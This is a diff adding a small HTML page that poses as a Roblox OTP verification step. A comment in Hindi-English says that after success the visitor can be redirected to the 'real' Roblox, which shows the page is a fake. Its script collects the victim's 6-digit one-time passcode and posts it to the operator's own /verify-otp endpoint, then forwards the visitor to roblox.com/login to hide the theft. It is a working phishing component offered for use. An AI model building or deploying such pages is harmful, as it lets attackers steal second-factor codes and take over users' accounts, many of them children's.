@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Verify OTP</title>
+  <style>
+    body { font-family: Arial, sans-serif; text-align: center; padding: 50px; }
+    input { padding: 10px; margin: 10px; width: 200px; }
+    button { padding: 10px 20px; background-color: #000; color: #fff; border: none; cursor: pointer; }
+  </style>
+</head>
+<body>
+  <h2>Enter OTP</h2>
+  <p>Please enter the code sent to your mobile.</p>
+  
+  <input id="otp" placeholder="6-digit OTP" />
+  <button onclick="verify()">Verify</button>
+
+  <script>
+    function verify() {
+      fetch("/verify-otp", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ otp: document.getElementById("otp").value })
+      })
+      .then(res => res.text())
+      .then(responseMsg => {
+          alert(responseMsg);
+          // Success hone par aap chahein to asli Roblox par redirect kar sakte hain
+          if(responseMsg.includes("success")) {
+              window.location.href = "https://www.roblox.com/login"; 
+          }
+      });
+    }
+  </script>
+</body>
+</html>
